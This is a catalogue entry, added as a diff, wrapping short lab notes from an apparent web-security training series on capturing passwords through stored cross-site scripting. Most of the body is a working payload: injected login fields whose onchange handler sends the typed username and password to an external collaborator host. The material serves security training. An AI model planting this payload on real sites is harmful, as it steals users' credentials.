@@ -1,0 +1,18 @@
+id: wsa/xss/lab-15/notes.txt
+title: Notes
+category: Payloads
+tool: null
+vuln_class: Xss
+tags:
+- wsa
+- xss
+source_repo: Web-Security-Academy-Series
+source_path: xss/lab-15/notes.txt
+source_url: https://github.com/LinuxUser255/Web-Security-Academy-Series/blob/main/xss/lab-15/notes.txt
+source_license: GPL-3.0-or-later
+upstream_hash: d672d768f0b9ee9cff714b44d868282f808cfbbbe82065088caa679b3ad573cd
+ingest_hash: 46b66d23b6c7c2f349ed42d80834881d7e765c0c86bec18f89ce202b43e8b8b7
+canonical: false
+flagged_for_review: false
+pending_upstream_hash: ''
+body_md: "Lab #15 - Exploiting cross-site scripting to capture passwords\n\nTarget Goal - Exploit stored XSS vulnerability in the blog comment functionality to exfiltrate the victim's username and password. \n\nAnalysis:\n\n<input name=username id=username>\n<input type=password name=password onchange=\"if(this.value.length) fetch('https://yegpr9y3bh9i9mgrxv32oywmedk48vwk.oastify.com', {\n    method: 'POST',\n    mode: 'no-cors',\n    body: username.value+':'+this.value\n});\">"
